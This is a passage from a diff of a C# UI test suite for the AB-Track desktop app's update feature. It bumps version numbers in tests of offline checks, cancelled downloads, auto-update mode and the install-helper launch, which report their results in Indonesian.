             Field("confirmInstall").SetValue(f,(Func<UpdateRelease,bool>)delegate{confirmCalled=true;return true;});
@@ -541,16 +552,16 @@ class UpdateChecks {
             if(oldStaged!=null)UpdateService.TryDeleteDirectory(oldStaged.StagingDir);
             Field("stagedUpdate").SetValue(f,null);
             var off=new FixtureTransport{Offline=true};
-            var offSvc=new UpdateService("0.8.3",off,workDir,installDir);
+            var offSvc=new UpdateService("0.8.4",off,workDir,installDir);
             Field("updateService").SetValue(f,offSvc);
             Click(f,"checkUpdate");
             bool offOk=WaitFor(delegate{return Find(f,"updateStatus").Text.Contains("Tidak dapat terhubung");},3000);
-            Check(offOk&&Find(f,"updateStatus").Text.Contains("0.8.4"),"Cek manual offline menampilkan status gagal dan versi terpasang");
+            Check(offOk&&Find(f,"updateStatus").Text.Contains("0.8.5"),"Cek manual offline menampilkan status gagal dan versi terpasang");
             Check(!Find(f,"updateAction").Visible&&!f.IsDisposed,"Offline tidak menawarkan unduhan dan aplikasi tetap jalan");
 
             // Cancel download
             var slow=new FixtureTransport{Payload=payload,Slow=true,JsonText=json};
-            var slowSvc=new UpdateService("0.8.3",slow,Path.Combine(tempRoot,"ui-work-cancel"),installDir);
+            var slowSvc=new UpdateService("0.8.4",slow,Path.Combine(tempRoot,"ui-work-cancel"),installDir);
             Field("updateService").SetValue(f,slowSvc);
             Field("stagedUpdate").SetValue(f,null);
             Click(f,"checkUpdate");
@@ -566,11 +577,11 @@ class UpdateChecks {
 
             // Auto mode: toggle on triggers check; status updates; no install/close.
             var autoTr=new FixtureTransport{Payload=payload,JsonText=json};
-            var autoSvc=new UpdateService("0.8.3",autoTr,Path.Combine(tempRoot,"ui-work-auto"),installDir);
+            var autoSvc=new UpdateService("0.8.4",autoTr,Path.Combine(tempRoot,"ui-work-auto"),installDir);
             Field("updateService").SetValue(f,autoSvc);
             Field("stagedUpdate").SetValue(f,null);
             Click(f,"autoUpdate");
-            bool autoOk=WaitFor(delegate{return autoTr.Gets>=1&&Find(f,"updateStatus").Text.Contains("Pembaruan 0.8.4 tersedia");},4000);
+            bool autoOk=WaitFor(delegate{return autoTr.Gets>=1&&Find(f,"updateStatus").Text.Contains("Pembaruan 0.8.5 tersedia");},4000);
             Check(autoOk&&AppSettings.Load().AutoUpdate,"Mode otomatis memeriksa saat toggle aktif dan tersimpan");
             Check(Field("stagedUpdate").GetValue(f)==null&&!f.IsDisposed&&Directory.GetFiles(installDir).Length==0,"Mode otomatis tidak menginstal atau menutup aplikasi");
             Click(f,"autoUpdate");
@@ -585,10 +596,10 @@ class UpdateChecks {
         AutoStart.OverrideKeyPath=testKeyPath;
         using(var f2=new AppForm()){
             var tr2=new FixtureTransport{Payload=payload,JsonText=json};
-            var svc2=new UpdateService("0.8.3",tr2,Path.Combine(tempRoot,"ui-work-startup"),installDir);
+            var svc2=new UpdateService("0.8.4",tr2,Path.Combine(tempRoot,"ui-work-startup"),installDir);
             Field("updateService").SetValue(f2,svc2);
             f2.Show();
-            bool autoStartup=WaitFor(delegate{return tr2.Gets>=1&&Find(f2,"updateStatus").Text.Contains("Pembaruan 0.8.4 tersedia");},4500);
+            bool autoStartup=WaitFor(delegate{return tr2.Gets>=1&&Find(f2,"updateStatus").Text.Contains("Pembaruan 0.8.5 tersedia");},4500);
             Check(autoStartup&&((StudioButton)Find(f2,"autoUpdate")).Checked,"Cek otomatis saat mulai berjalan bila opt-in aktif");
             Check(!f2.IsDisposed&&Field("stagedUpdate").GetValue(f2)==null,"Cek otomatis saat mulai tidak menginstal atau menutup aplikasi");
         }
@@ -606,7 +617,7 @@ class UpdateChecks {
             Click(f4,"sideSettings");
             string work4=Path.Combine(tempRoot,"ui-work-launch");
             var tr4=new FixtureTransport{Payload=payload,JsonText=json};
-            var svc4=new UpdateService("0.8.3",tr4,work4,installDir);
+            var svc4=new UpdateService("0.8.4",tr4,work4,installDir);
             Field("updateService").SetValue(f4,svc4);
             Click(f4,"checkUpdate");
             WaitFor(delegate{return Find(f4,"updateStatus").Text.Contains("tersedia");},3000);
@@ -617,7 +628,7 @@ class UpdateChecks {
             Field("updateLauncher").SetValue(f4,(Func<StagedUpdate,bool>)delegate(StagedUpdate s){seen=s;return true;});
             Click(f4,"updateAction");
             Pump(120);
-            Check(seen!=null&&seen.Release.VersionText=="0.8.4"&&f4.IsDisposed,"Konfirmasi pasang memanggil peluncur helper lalu menutup aplikasi");
+            Check(seen!=null&&seen.Release.VersionText=="0.8.5"&&f4.IsDisposed,"Konfirmasi pasang memanggil peluncur helper lalu menutup aplikasi");
             Check(Directory.GetFiles(installDir).Length==0,"Peluncur uji tidak mengubah folder instalasi langsung");
         }
     }
@@ -635,7 +646,7 @@ class UpdateChecks {
             Directory.CreateDirectory(tempRoot);
             realRunBefore=RealRunValue();
             testKeyPath="Software\\AB-Track-QA\\"+Process.GetCurrentProcess().Id;
-            string builtExe=Path.Combine(AppDomain.CurrentDomain.BaseDirectory,"AB-Track-0.8.4.exe");
+            string builtExe=Path.Combine(AppDomain.CurrentDomain.BaseDirectory,"AB-Track-0.8.5.exe");
             if(!File.Exists(builtExe))throw new Exception("EXE build tidak ditemukan: "+builtExe);
             TestSettingsAndStartup();
             TestReleaseParsing();
